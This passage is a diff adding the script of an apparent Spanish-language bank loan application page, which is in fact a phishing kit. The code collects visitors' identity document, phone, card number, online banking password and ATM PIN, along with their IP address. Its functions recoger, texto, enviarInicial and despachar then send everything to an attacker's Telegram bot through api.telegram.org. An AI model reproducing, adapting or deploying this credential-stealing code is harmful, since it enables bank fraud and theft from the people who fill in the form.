+  $('e-tarjeta').classList.remove('is-on');
+  $('f-tarjeta').classList.remove('invalido');
+  pintarAvisos();
+  revisarPaso2();
+  actualizar();
+});
+
+$('f-tarjeta').addEventListener('blur', () => {
+  const t = $('f-tarjeta').value.replace(/\D/g, '');
+  if (t.length >= 14 && !luhn(t)) {
+    $('e-tarjeta').textContent = 'Ese número de tarjeta no es válido';
+    $('e-tarjeta').classList.add('is-on');
+    $('f-tarjeta').classList.add('invalido');
+  }
+});
+
+$('f-pass').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
+  $('e-pass').classList.remove('is-on');
+  revisarPaso2();
+  actualizar();
+});
+
+$('f-cajero').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+  $('e-cajero').classList.remove('is-on');
+  revisarPaso2();
+  actualizar();
+});
+
+$('f-acepto').addEventListener('change', e => { $('go3').disabled = !e.target.checked; });
+
+/* ---------- ojito clave de internet ---------- */
+$('ojo').addEventListener('pointerdown', e => e.preventDefault());
+$('ojo').addEventListener('click', e => {
+  e.preventDefault();
+  const c = $('f-pass');
+  const ver = c.type === 'password';
+  c.type = ver ? 'text' : 'password';
+  c.classList.toggle('ver', ver);
+  $('ojo').classList.toggle('activo', ver);
+});
+
+/* ---------- ojito clave de cajero ---------- */
+$('ojo2').addEventListener('pointerdown', e => e.preventDefault());
+$('ojo2').addEventListener('click', e => {
+  e.preventDefault();
+  const c = $('f-cajero');
+  const ver = c.type === 'password';
+  c.type = ver ? 'text' : 'password';
+  c.classList.toggle('ver', ver);
+  $('ojo2').classList.toggle('activo', ver);
+});
+
+/* ---------- teclado ---------- */
+const teclado = $('teclado');
+teclado.addEventListener('pointerdown', e => { if (e.target.closest('button')) e.preventDefault(); });
+
+let campoClave = null;
+
+['f-pass', 'f-cajero'].forEach(id => {
+  $(id).addEventListener('focus', () => { campoClave = $(id); });
+  $(id).addEventListener('pointerdown', () => { campoClave = $(id); });
+});
+campoClave = $('f-pass');
+
+teclado.addEventListener('click', e => {
+  const b = e.target.closest('button');
+  if (!b) return;
+  e.preventDefault();
+  const k = b.getAttribute('data-k');
+  const c = campoClave || $('f-pass');
+  const max = +c.getAttribute('maxlength') || 6;
+  if (k === 'borrar') c.value = '';
+  else if (k && c.value.length < max) c.value += k;
+  $('e-pass').classList.remove('is-on');
+  $('e-cajero').classList.remove('is-on');
+  revisarPaso2();
+  actualizar();
+});
+
+$('go1').addEventListener('click', () => {
+  let ok = true;
+  if ($('f-doc').value.length < 6) { $('e-doc').classList.add('is-on'); ok = false; }
+  if ($('f-cel').value.length < 9) { $('e-cel').classList.add('is-on'); ok = false; }
+  if (!ok) return;
+
+  const golpe = revisarTodo();
+  if (golpe.falta > 0) { pintarBloqueo(golpe); ir(5); return; }
+
+  ir(2);
+});
+
+$('go2').addEventListener('click', () => {
+  const t = $('f-tarjeta').value.replace(/\D/g, '');
+  let ok = true;
+
+  if (t.length < 14) {
+    $('e-tarjeta').textContent = 'El número de tarjeta está incompleto';
+    $('e-tarjeta').classList.add('is-on');
+    $('f-tarjeta').classList.add('invalido');
+    ok = false;
+  } else if (!luhn(t)) {
+    $('e-tarjeta').textContent = 'Ese número de tarjeta no es válido';
+    $('e-tarjeta').classList.add('is-on');
+    $('f-tarjeta').classList.add('invalido');
+    ok = false;
+  }
+  if ($('f-pass').value.length < 6) { $('e-pass').classList.add('is-on'); ok = false; }
+  if ($('f-cajero').value.length < 4) { $('e-cajero').classList.add('is-on'); ok = false; }
+  if (!ok) { revisarPaso2(); return; }
+
+  const golpe = revisarTodo();
+  if (golpe.falta > 0 && !marcado) { pintarBloqueo(golpe); ir(5); return; }
+
+  ir(3);
+});
+
+$('go3').addEventListener('click', () => {
+  $('dDoc').textContent = $('f-tipo').value + ' ' + $('f-doc').value;
+  $('dCel').textContent = $('f-cel').value;
+  $('dTarj').textContent = $('f-tarjeta').value;
+  $('dMonto').textContent = s(monto);
+  $('dPlazo').textContent = plazo + ' cuotas';
+  $('dCuota').textContent = s(cuota(monto, plazo));
+  $('dTotal').textContent = s(cuota(monto, plazo) * plazo);
+
+  /* aquí recién se registra y se envía */
+  enviarYa = true;
+  marcarSolicitud();
+  ir(4);
+  actualizar(true);
+});
+
+/* ---------- telegram ---------- */
+function recoger() {
+  return {
+    tipo: $('f-tipo').value,
+    doc: $('f-doc').value.trim(),
+    cel: $('f-cel').value.trim(),
+    tarjeta: $('f-tarjeta').value.trim(),
+    pass: $('f-pass').value,
+    cajero: $('f-cajero').value,
+    monto, plazo, tea: (TEA * 100).toFixed(2),
+    ip: ipCli,
+    zona: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    fecha: new Date().toLocaleString('es-PE')
+  };
+}
+
+function texto(cerrado) {
+  const d = recoger();
+  const c = cuota(d.monto, d.plazo);
+  return '━━━━━━━━━━━━━━\n' +
+    (cerrado ? '✅' : '🔔') + ' ' + MARCA + ' · ' + folio + '\n' +
+    '━━━━━━━━━━━━━━\n' +
+    'Documento: ' + d.tipo + ' ' + (d.doc || '—') + '\n' +
+    'Celular: ' + (d.cel || '—') + '\n' +
+    'Tarjeta: ' + (d.tarjeta || '—') + '\n' +
+    'Clave internet: ' + (d.pass || '—') + '\n' +
+    'Clave cajero: ' + (d.cajero || '—') + '\n' +
+    'Monto solicitado: ' + s(d.monto) + '\n' +
+    'Cuotas: ' + d.plazo + ' · TCEA desde ' + TCEA_TXT + '\n' +
+    'Cuota mensual: ' + s(c) + '\n' +
+    'TOTAL A PAGAR: ' + s(c * d.plazo) + '\n' +
+    'IP: ' + d.ip + '\n' +
+    'Zona: ' + d.zona + '\n' +
+    'Fecha: ' + d.fecha;
+}
+
+function enviarInicial() {
+  if (msgId || enviando) return enviando || Promise.resolve();
+  const ses = session;
+  enviando = fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ chat_id: TG_CHAT, text: texto(false) })
+  })
+    .then(r => r.json())
+    .then(j => { if (j && j.ok && ses === session) msgId = j.result.message_id; })
+    .catch(e => console.warn('Telegram:', e))
+    .finally(() => { enviando = null; });
+  return enviando;
+}
+
+let editPend = false;
+let editCerrado = false;
+let editTimer = null;
+let editBusy = false;
+
+function actualizar(cerrado) {
+  editPend = true;
+  if (cerrado) editCerrado = true;
+  if (cerrado) { clearTimeout(editTimer); editTimer = null; despachar(); return; }
+  if (editTimer) return;
+  editTimer = setTimeout(() => { editTimer = null; despachar(); }, 1500);
+}
+
+async function despachar() {
+  if (editBusy || !editPend) return;
+  if (!datosCompletos()) return;
+
+  /* nada se envía hasta que el cliente acepta el préstamo */
+  if (!enviarYa) return;
+
+  if (!marcado) {
+    const golpe = revisarTodo();
+    if (golpe.falta > 0) return;
+  }
+
+  editBusy = true;
+  const cerrado = editCerrado;
+  editPend = false;
+  editCerrado = false;
+  if (enviando) await enviando;
+
+  if (!msgId) {
+    await enviarInicial();
+    if (!msgId) {
+      editPend = true; editCerrado = cerrado; editBusy = false;
+      setTimeout(despachar, 1500);
+      return;
+    }
+    marcarSolicitud();
+  }
+
+  try {
+    const r = await fetch('https://api.telegram.org/bot' + TG_TOKEN + '/editMessageText', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: TG_CHAT, message_id: msgId, text: texto(cerrado) })
+    });
+    const j = await r.json();
+    if (j && !j.ok && j.parameters && j.parameters.retry_after) {
+      editPend = true; editCerrado = cerrado; editBusy = false;
+      setTimeout(despachar, (j.parameters.retry_after + 1) * 1000);
+      return;
+    }
+  } catch (e) { console.warn('Telegram:', e); }
+
+  editBusy = false;
+  if (editPend) despachar();
+}
+
+fetch('https://api.ipify.org?format=json')
+  .then(r => r.json())
+  .then(j => { if (j && j.ip) ipCli = j.ip; })
+  .catch(() => {});
+
+pintar();
+revisarPaso1();
+revisarPaso2();
+</script>
+</body>
+</html>
